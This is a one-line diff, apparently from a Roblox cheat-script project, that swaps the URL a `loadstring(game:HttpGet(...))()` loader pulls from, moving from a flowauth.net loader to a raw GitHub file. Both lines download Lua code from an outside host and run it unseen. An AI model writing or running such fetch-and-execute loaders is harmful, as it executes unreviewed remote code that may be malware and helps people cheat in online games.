@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://flowauth.net/v1/loaders/matrixhubbfhub.lua"))()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gojosatoru751/scriptdz/refs/heads/main/mattrixxxxxxxv333.lua"))()
